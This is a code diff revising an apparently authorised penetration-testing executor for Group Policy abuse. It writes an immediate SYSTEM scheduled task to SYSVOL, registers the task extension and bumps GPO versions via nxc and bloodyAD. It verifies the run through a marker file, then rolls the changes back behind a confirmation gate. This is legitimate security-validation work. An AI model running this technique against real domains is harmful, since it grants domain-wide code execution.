@@ -1,67 +1,18 @@
-"""GPO-ABUSE validation executor -- T3 (ACL / object-takeover edges).
+"""GPO-ABUSE proof recipe with guarded Group Policy writes.
 
-The MOST UNVERIFIED of the 7 T3 recipes (GPO internals -- ``versionNumber``
-bump semantics, the Scheduled Tasks Preference XML shape -- are genuinely
-intricate; flagged loudly here, not glossed over, the same honesty flag
-``certifried.py``/``esc8.py`` already carry for similarly intricate recipes):
+The executor confirms the operator's GPO ACE, requires a readable and matching
+LDAP/SYSVOL version baseline, and currently requires an existing
+ScheduledTasks.xml so byte-identical task restoration is possible. It writes a
+uniquely marked harmless ImmediateTaskV2, reads back its exact bytes, registers
+the documented Scheduled Tasks client-side extension, and advances the computer
+version in both gpt.ini and LDAP. It reads each value back before accepting a
+linked-client marker. Rollback restores the task and original extension list,
+advances both computer versions again, and verifies all four artifacts.
 
-    impacket-dacledit -action read                          (confirm precondition
-                                                        GenericAll/GenericWrite
-                                                        over the GPO AD object)
-    ctx.destructive_confirmer.confirm("gpo_abuse_immediate_task", ...)
-                                                        (warn-press-yes, BEFORE
-                                                        any SYSVOL write)
-    nxc smb <dc> --get-file  SYSVOL\\...\\ScheduledTasks.xml
-                                                        (BASELINE snapshot, read
-                                                        before any mutation;
-                                                        missing baseline stops)
-    nxc smb <dc> --put-file  <malicious ScheduledTasks.xml>
-                                                        (an immediate SYSTEM
-                                                        task running a
-                                                        harmless, uniquely-
-                                                        marked proof command)
-    nxc smb <dc> --get-file  (readback -- byte-compare against what was
-                              written = "task write confirmed", never the put
-                              call's own exit code)
-    bloodyAD ... set object <gpo-dn> versionNumber -v <old+1>
-                                                        (best-effort bump so
-                                                        clients re-pull;
-                                                        UNVERIFIED exact
-                                                        machine/user-version
-                                                        split -- pin in-lab)
-    IF linked_host given: bounded poll nxc smb <linked_host> --get-file for
-       the marker file the task drops (exercise_ok =
-       predicates.file_present_nonempty(<fetched path>) -- literally the
-       plan's own formula) -- best-effort, NEVER over-claimed: no linked_host
-       -> exercise_ok stays False and an advisory is always attached so the
-       weaker (write+version-only) proof is never silently indistinguishable
-       from a confirmed one.
-    ROLLBACK (byte-identical, the strongest possible confirmation):
-       nxc smb <dc> --put-file  the BASELINE bytes back
-       nxc smb <dc> --get-file  once more, byte-compare against baseline
-       bloodyAD ... versionNumber bumped FORWARD again (never decremented --
-                                 AD GPO versioning is monotonic; an explicit,
-                                 honest limitation, not hidden)
-
-Mutating AND destructive -- FIXED (not conservative like GENERIC-ALL's class-
-level flag): an immediate SYSTEM-context scheduled task is a genuine code-exec
-side effect the moment a client re-pulls, so the per-call runtime gate
-(``ctx.destructive_confirmer``) fires BEFORE any SYSVOL write, the same
-contract as ``force_change_password.py``.
-
-Unlike every other T3 recipe's GET/PUT-adjacent proof, this executor does NOT
-parse nxc's own (UNVERIFIED) stdout wording to decide file-transfer success --
-there is nothing useful to pin in-lab for "did the bytes land" beyond what the
-codebase can check directly: GET success is "the local destination file is now
-a non-empty file" (``predicates.file_present_nonempty`` -- literally the
-plan's own exercise-step formula, reused here for the baseline/write/rollback
-GETs too); PUT success is only ever confirmed by a follow-up GET + byte-
-compare, mirroring ``openshares.py``'s write-then-readback house style. Only a
-hard runner-level failure (``_tool_errored``) is treated as a transport
-problem distinct from an honest "remote file absent."
-
-``verified_recipe=False`` (recipe-known, not lab-proven, like every T3
-executor).
+The recipe remains unverified: the owned lab has no existing ScheduledTasks.xml,
+so a deletion-capable rollback path and linked-client live proof are still
+required. The task is removed during rollback; no reusable capability is
+produced. A destructive confirmation gate runs before every SYSVOL write.
 """
 from __future__ import annotations
 from .. import netresolve
@@ -79,20 +30,16 @@ from ..predicates import file_present_nonempty
 from .. import proof
 from .. import states
 from .base import (ValidationExecutor, ExecutorContext, StepRecord, RunResult,
-                   redact_argv, Capability, CAP_NONE)
+                   redact_argv)
 from .acl_common import dacledit_read_argv, confirm_ace, _RE_ACE_GENERIC_ALL, _RE_ACE_GENERIC_WRITE
-from .gpo_protocol import GpoProtocolError, parse_gpt_version
+from .gpo_protocol import (GpoProtocolError, add_task_extension, next_machine_version,
+                           parse_gpt_version, rewrite_gpt_version)
 
 
-# bloodyAD versionNumber set-confirmation marker (same literal/style as
-# generic_all.py's _RE_BLOODYAD_SET_OK -- modest duplication, zero
-# cross-module coupling, same rationale throughout T3). UNVERIFIED -- pin
-# in-lab.
-_RE_GPO_VERSION_SET_OK = re.compile(
-    r"(successfully (set|updated)|attribute.*(updated|set))", re.I)
-# Numeric-extraction only (not a success/failure marker) -- parses a bloodyAD
-# attribute-read's echoed value, same spirit as acl_common.py's _RE_OWNER_VALUE.
+# Numeric extraction only; readback, rather than a write message, proves a
+# version change.
 _RE_GPO_VERSION_VALUE = re.compile(r"versionNumber\s*[:=]\s*(-?\d+)", re.I)
+_RE_GPO_EXT_VALUE = re.compile(r"(?im)^gPCMachineExtensionNames:\s*(.*)$")
 _GUID = re.compile(
     r"(?:\{[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-"
     r"[0-9a-fA-F]{4}-[0-9a-fA-F]{12}\}|"
@@ -173,17 +120,17 @@ class GpoAbuseExecutor(ValidationExecutor):
     mutating = True
     destructive = True
     verified_recipe = False
+    # The harmless marker proves client execution, but rollback removes the
+    # task and yields no reusable credential or access capability.
     pre = frozenset({states.S0_USER_CREDS})
-    eff = frozenset({states.S_ACL_CONTROL})
+    eff = frozenset()
     recipe_ref = ("T3 GPO-ABUSE = dacledit read (confirm precondition GenericAll/"
                   "GenericWrite over the GPO AD object) ; DESTRUCTIVE-CONFIRM gate "
-                  "; nxc --get-file baseline ScheduledTasks.xml (absent stops) ; "
-                  "nxc --put-file malicious immediate SYSTEM task ; "
-                  "nxc --get-file readback = task write confirmed ; bloodyAD bump "
-                  "versionNumber (best-effort) ; best-effort exercise poll if "
-                  "linked_host given ; ROLLBACK byte-identical restore + versionNumber "
-                  "bumped forward again (monotonic, never decremented) (recipe-known, "
-                  "NOT lab-proven, the most UNVERIFIED of the 7)")
+                  "; require matching LDAP/GPT versions and existing task file ; "
+                  "write/readback harmless ImmediateTaskV2, Scheduled Tasks CSE, "
+                  "and both computer versions ; verify linked-client marker ; "
+                  "ROLLBACK task/CSE restore and dual-version forward bump with "
+                  "readback (recipe-known, NOT lab-proven)")
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
@@ -210,11 +157,9 @@ class GpoAbuseExecutor(ValidationExecutor):
             ),
             ParamSpec(
                 name="linked_host", kind="target_host",
-                description="One machine linked to the GPO, used ONLY to "
-                            "best-effort VERIFY the task actually ran there. The "
-                            "technique still fires without it, with a narrower "
-                            "proof (task write + versionNumber bump only -- "
-                            "execution never independently confirmed).",
+                description="One machine linked to the GPO, used to verify the "
+                            "task actually ran there. Without it, the task write "
+                            "can be checked but execution remains unproved.",
                 recommended=entity.get("linked_host") or "",
                 rationale="Optional -- the aranum finding's own linked-computer "
                           "fact, if any.",
@@ -242,8 +187,9 @@ class GpoAbuseExecutor(ValidationExecutor):
             "(immediate SYSTEM task, harmless uniquely-marked proof command)",
             f"nxc smb {dc} <auth> --get-file '{unc}' <readback>  (byte-compare = "
             "task write confirmed)",
-            f"bloodyAD ... --host {dc} set object '{gpo_dn}' versionNumber -v "
-            "<old+1>  (best-effort bump, UNVERIFIED machine/user-version split)",
+            f"bloodyAD ... --host {dc} set object '{gpo_dn}' "
+            "gPCMachineExtensionNames <scheduled-task CSE>; write/readback "
+            "gpt.ini and LDAP computer version (same value)",
         ]
         if v["linked_host"]:
             lines.append(f"bounded poll: nxc smb {v['linked_host']} <auth> "
@@ -252,9 +198,8 @@ class GpoAbuseExecutor(ValidationExecutor):
         else:
             lines.append("no linked_host -> execution NOT independently "
                          "confirmed (advisory attached)")
-        lines.append("ROLLBACK: byte-identical restore of baseline + "
-                     "versionNumber bumped forward again "
-                     "(monotonic, never decremented)")
+        lines.append("ROLLBACK: byte-identical task and CSE restore; advance "
+                     "both computer versions again and verify readback")
         return lines
 
     # ---------------------------------------------------------------- execute
@@ -330,6 +275,27 @@ class GpoAbuseExecutor(ValidationExecutor):
                 or gpt_version is None or ldap_version != gpt_version):
             errors.append("gpo_version_baseline_invalid")
             return self._artifact(steps, gate, mutation, None, False, errors)
+        ext_argv = _bloodyad_auth_argv(cfg, dc) + [
+            "get", "object", gpo_dn, "--attr", "gPCMachineExtensionNames"]
+        res = ctx.runner.run(ext_argv, timeout=cfg.tool_timeout_s)
+        ext_match = (_RE_GPO_EXT_VALUE.search((res.stdout or "") + (res.stderr or ""))
+                     if res.returncode == 0 and not _tool_errored(res) else None)
+        baseline_extension = ext_match.group(1).strip() if ext_match else None
+        try:
+            staged_extension = add_task_extension(baseline_extension)
+            ext_valid = baseline_extension is not None
+        except GpoProtocolError:
+            staged_extension, ext_valid = "", False
+        record("baseline_machine_extensions", ext_argv, res, ext_valid)
+        if not ext_valid:
+            errors.append("gpo_extension_baseline_invalid")
+            return self._artifact(steps, gate, mutation, None, False, errors)
+        gpt_unc = _sysvol_gpt_unc(cfg.domain, gpo_guid)
+        gpt_bytes = gpt_path.read_bytes()
+        new_version = next_machine_version(ldap_version)
+        staged_gpt = rewrite_gpt_version(gpt_bytes, ldap_version, new_version)
+        rollback_version = next_machine_version(new_version)
+        rollback_gpt = rewrite_gpt_version(staged_gpt, new_version, rollback_version)
 
         # 3) BASELINE snapshot -- read BEFORE any mutation; absent stops until
         #    a deletion-capable rollback adapter is available. --------------
@@ -338,7 +304,8 @@ class GpoAbuseExecutor(ValidationExecutor):
         base_get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
                         "--get-file", unc, str(baseline_path)]
         res = ctx.runner.run(base_get_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
-        baseline_existed = file_present_nonempty(str(baseline_path))
+        baseline_existed = bool(res.returncode == 0 and not _tool_errored(res)
+                                and file_present_nonempty(str(baseline_path)))
         baseline_bytes = baseline_path.read_bytes() if baseline_existed else None
         record("baseline_snapshot", base_get_argv, res, not _tool_errored(res),
               note=(f"baseline present ({len(baseline_bytes)} bytes)" if baseline_existed
@@ -360,17 +327,21 @@ class GpoAbuseExecutor(ValidationExecutor):
         malicious_path.write_bytes(malicious_bytes)
         put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
                    "--put-file", str(malicious_path), unc]
-        ctx._pending_teardown = {"args": (dc, gpo_dn, unc, marker, baseline_existed, baseline_bytes,)}
+        ctx._pending_teardown = {"args": (
+            dc, gpo_dn, unc, marker, baseline_existed, baseline_bytes,
+            baseline_extension, gpt_unc, rollback_gpt, rollback_version)}
         res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
-        put_ran = not _tool_errored(res)
+        put_ran = res.returncode == 0 and not _tool_errored(res)
         record("write_malicious_task", put_argv, res, put_ran,
               note="put issued" if put_ran else "put call errored")
 
         write_readback_path = out_dir / "write_readback_tasks.xml"
+        write_readback_path.unlink(missing_ok=True)
         get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
                    "--get-file", unc, str(write_readback_path)]
         res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
-        task_write_confirmed = (file_present_nonempty(str(write_readback_path))
+        task_write_confirmed = (res.returncode == 0 and not _tool_errored(res)
+                                and file_present_nonempty(str(write_readback_path))
                                 and write_readback_path.read_bytes() == malicious_bytes)
         record("confirm_task_write", get_argv, res, task_write_confirmed,
               note="task write confirmed (byte-identical readback)"
@@ -380,10 +351,17 @@ class GpoAbuseExecutor(ValidationExecutor):
             return self._artifact(steps, gate, mutation, None, False, errors)
         mutation["applied"] = True
 
-        # 5) bump versionNumber so clients re-pull (best-effort; UNVERIFIED
-        #    exact machine/user-version split -- pin in-lab) ------------------
-        _old_version, version_set_ok = self._bump_version(ctx, cfg, dc, gpo_dn,
-                                                           steps, errors, record)
+        # 5) register the Scheduled Tasks CSE and advance both computer-version
+        #    halves. Every write is followed by an independent readback.
+        extension_ok = self._set_extension(
+            ctx, cfg, dc, gpo_dn, staged_extension, record, "apply")
+        versions_ok = self._write_version_pair(
+            ctx, cfg, dc, gpo_dn, gpt_unc, staged_gpt, new_version, record, "apply")
+        if not extension_ok or not versions_ok:
+            errors.append("gpo_policy_write_unverified")
+            self._rollback(ctx, cfg, *ctx._pending_teardown["args"],
+                           mutation, steps, errors, record)
+            return self._artifact(steps, gate, mutation, None, False, errors)
 
         # 6) best-effort exercise, never over-claimed --------------------------
         exercise_ok = False
@@ -393,7 +371,7 @@ class GpoAbuseExecutor(ValidationExecutor):
         else:
             errors.append("advisory:no_linked_host_exercise_not_confirmed")
 
-        ok = exercise_ok if linked_host else bool(task_write_confirmed and version_set_ok)
+        ok = exercise_ok
         predicate = (f"deployed an immediate SYSTEM-context scheduled task via a "
                     f"writable GPO ({gpo_guid})" +
                     (f" linked to {linked_host}, execution confirmed" if exercise_ok
@@ -408,54 +386,60 @@ class GpoAbuseExecutor(ValidationExecutor):
 
         # 7) rollback: byte-identical restore + versionNumber bumped forward
         #    again (monotonic, never decremented) -----------------------------
-        self._rollback(ctx, cfg, dc, gpo_dn, unc, marker, baseline_existed,
-                       baseline_bytes, mutation, steps, errors, record)
+        self._rollback(ctx, cfg, *ctx._pending_teardown["args"],
+                       mutation, steps, errors, record)
 
-        complete = bool(ok and mutation["rollback"]["performed"])
+        complete = bool(ok and mutation["rollback"]["verified"])
         return self._artifact(steps, gate, mutation, terminal_fact, complete, errors)
 
-    # ---------------------------------------------------------------- composition (C)
-    def produced(self, ctx, finding, params, artifact) -> list[Capability]:
-        gpo_guid = params["gpo_guid"].value or ""
-        linked_host = params["linked_host"].value or ""
-        if not artifact.get("complete"):
-            return []
-        principal = linked_host or gpo_guid
-        return [Capability(state=states.control_for(principal), channel=CAP_NONE,
-                           principal=principal)]
-
     # ---------------------------------------------------------------- helpers
-    def _bump_version(self, ctx, cfg, dc, gpo_dn, steps, errors,
-                      record) -> tuple[Optional[int], bool]:
-        """Read the current versionNumber (best-effort) and bump it +1.
-
-        Returns ``(the value actually read, whether the SET call reported
-        success)``. UNVERIFIED -- the exact machine/user-version split is not
-        modeled; pin in-lab (flagged explicitly in the module docstring). An
-        unreadable baseline value never blocks the bump -- it is attempted
-        from ``0`` with an advisory, same fail-open spirit as every other
-        precondition in this codebase.
-        """
-        get_argv = _bloodyad_auth_argv(cfg, dc) + ["get", "object", gpo_dn,
-                                                    "--attr", "versionNumber"]
-        res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
-        text = (res.stdout or "") + (res.stderr or "")
-        m = _RE_GPO_VERSION_VALUE.search(text) if not _tool_errored(res) else None
-        current = int(m.group(1)) if m else None
-        record("read_version_number", get_argv, res, current is not None,
-              note=f"versionNumber={current}" if current is not None
-                   else "versionNumber unreadable")
-        if current is None:
-            errors.append("advisory:gpo_baseline_version_unreadable_bump_best_effort")
-        new_version = (current or 0) + 1
-        set_argv = _bloodyad_auth_argv(cfg, dc) + ["set", "object", gpo_dn,
-                                                   "versionNumber", "-v", str(new_version)]
+    def _set_extension(self, ctx, cfg, dc, gpo_dn, value, record, prefix) -> bool:
+        set_argv = _bloodyad_auth_argv(cfg, dc) + [
+            "set", "object", gpo_dn, "gPCMachineExtensionNames", "-v", value]
         res = ctx.runner.run(set_argv, timeout=cfg.tool_timeout_s)
-        set_out = (res.stdout or "") + (res.stderr or "")
-        set_ok = bool(_RE_GPO_VERSION_SET_OK.search(set_out))
-        record("bump_version_number", set_argv, res, set_ok,
-              note=f"versionNumber -> {new_version}" if set_ok else "version bump failed")
-        return (current, set_ok)
+        record(prefix + "_extension_write", set_argv, res,
+               res.returncode == 0 and not _tool_errored(res))
+        get_argv = _bloodyad_auth_argv(cfg, dc) + [
+            "get", "object", gpo_dn, "--attr", "gPCMachineExtensionNames"]
+        res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
+        match = (_RE_GPO_EXT_VALUE.search((res.stdout or "") + (res.stderr or ""))
+                 if res.returncode == 0 and not _tool_errored(res) else None)
+        verified = bool(match and match.group(1).strip() == value)
+        record(prefix + "_extension_readback", get_argv, res, verified)
+        return verified
+
+    def _write_version_pair(self, ctx, cfg, dc, gpo_dn, gpt_unc, gpt_data,
+                            version, record, prefix) -> bool:
+        """Write/read back SYSVOL and LDAP computer versions, in that order."""
+        out_dir = Path(ctx.output_dir)
+        source = out_dir / (prefix + "_gpt.ini")
+        source.write_bytes(gpt_data)
+        put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
+                    "--put-file", str(source), gpt_unc]
+        res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
+        record(prefix + "_gpt_write", put_argv, res,
+               res.returncode == 0 and not _tool_errored(res))
+        readback = out_dir / (prefix + "_gpt_readback.ini")
+        readback.unlink(missing_ok=True)
+        get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
+                    "--get-file", gpt_unc, str(readback)]
+        res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
+        gpt_ok = bool(res.returncode == 0 and not _tool_errored(res)
+                      and readback.is_file() and readback.read_bytes() == gpt_data)
+        record(prefix + "_gpt_readback", get_argv, res, gpt_ok)
+        set_argv = _bloodyad_auth_argv(cfg, dc) + [
+            "set", "object", gpo_dn, "versionNumber", "-v", str(version)]
+        res = ctx.runner.run(set_argv, timeout=cfg.tool_timeout_s)
+        record(prefix + "_ldap_version_write", set_argv, res,
+               res.returncode == 0 and not _tool_errored(res))
+        get_argv = _bloodyad_auth_argv(cfg, dc) + [
+            "get", "object", gpo_dn, "--attr", "versionNumber"]
+        res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
+        match = (_RE_GPO_VERSION_VALUE.search((res.stdout or "") + (res.stderr or ""))
+                 if res.returncode == 0 and not _tool_errored(res) else None)
+        ldap_ok = bool(match and int(match.group(1)) == version)
+        record(prefix + "_ldap_version_readback", get_argv, res, ldap_ok)
+        return gpt_ok and ldap_ok
 
     def _poll_exercise(self, ctx, cfg, linked_host, marker, out_dir, record) -> bool:
         """Best-effort, bounded poll for the marker file the deployed task
@@ -466,12 +450,14 @@ class GpoAbuseExecutor(ValidationExecutor):
         fire-each-iteration SMB check, not a long-running listener (plan §2.7).
         """
         marker_path = out_dir / f"exercise_marker_{marker}.txt"
+        marker_path.unlink(missing_ok=True)
         get_argv = ["nxc", "smb", linked_host, *_nxc_auth_flags(cfg), "--get-file",
                    f"C:\\Windows\\Temp\\t3_gpo_abuse_{marker}.txt", str(marker_path)]
         start = time.monotonic()
         while True:
             res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
-            if file_present_nonempty(str(marker_path)):
+            if (res.returncode == 0 and not _tool_errored(res)
+                    and file_present_nonempty(str(marker_path))):
                 record("exercise_poll", get_argv, res, True,
                       note=f"marker confirmed on {linked_host}")
                 return True
@@ -491,7 +477,8 @@ class GpoAbuseExecutor(ValidationExecutor):
 
     # ---------------------------------------------------------------- rollback
     def _rollback(self, ctx, cfg, dc, gpo_dn, unc, marker, baseline_existed,
-                  baseline_bytes, mutation, steps, errors, record) -> None:
+                  baseline_bytes, baseline_extension, gpt_unc, rollback_gpt,
+                  rollback_version, mutation, steps, errors, record) -> None:
         if not mutation["applied"]:
             return
         out_dir = Path(ctx.output_dir)
@@ -499,9 +486,8 @@ class GpoAbuseExecutor(ValidationExecutor):
             errors.append("gate_denied:rollback")
             return
         mutation["rollback"]["performed"] = True
-        mutation["rollback"]["method"] = ("nxc byte-identical SYSVOL restore + "
-                                          "bloodyAD versionNumber bumped forward "
-                                          "again (monotonic, never decremented)")
+        mutation["rollback"]["method"] = (
+            "SYSVOL task restore + CSE restore + matched GPT/LDAP version forward bump")
 
         if not baseline_existed or baseline_bytes is None:
             errors.append("rollback_unverified")
@@ -512,30 +498,32 @@ class GpoAbuseExecutor(ValidationExecutor):
         put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
                    "--put-file", str(restore_source), unc]
         res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s)
-        put_ran = not _tool_errored(res)
+        put_ran = res.returncode == 0 and not _tool_errored(res)
         record("rollback_restore_put", put_argv, res, put_ran,
               note="baseline restored")
 
         restore_readback = out_dir / "restore_readback_tasks.xml"
+        restore_readback.unlink(missing_ok=True)
         get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
                    "--get-file", unc, str(restore_readback)]
         res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
         restored_bytes = (restore_readback.read_bytes()
                           if file_present_nonempty(str(restore_readback)) else None)
-        bind_ok = restored_bytes is not None
+        bind_ok = res.returncode == 0 and not _tool_errored(res) and restored_bytes is not None
         verified = bool(bind_ok and restored_bytes == baseline_bytes)
         record("rollback_verify_readback", get_argv, res, verified,
               note="byte-identical restore confirmed" if verified
                    else "restore not confirmed (unverified)")
 
-        # versionNumber bumped FORWARD again -- monotonic AD GPO versioning
-        # means it can never be decremented back to the pre-run value; stated
-        # as an explicit, honest limitation, never hidden.
-        self._bump_version(ctx, cfg, dc, gpo_dn, steps, errors, record)
+        extension_ok = self._set_extension(
+            ctx, cfg, dc, gpo_dn, baseline_extension, record, "rollback")
+        versions_ok = self._write_version_pair(
+            ctx, cfg, dc, gpo_dn, gpt_unc, rollback_gpt,
+            rollback_version, record, "rollback")
         errors.append("advisory:gpo_version_number_not_reverted_monotonic_versioning")
 
-        mutation["rollback"]["verified"] = verified
-        if not verified:
+        mutation["rollback"]["verified"] = verified and extension_ok and versions_ok
+        if not mutation["rollback"]["verified"]:
             errors.append("rollback_unverified")
 
     @staticmethod
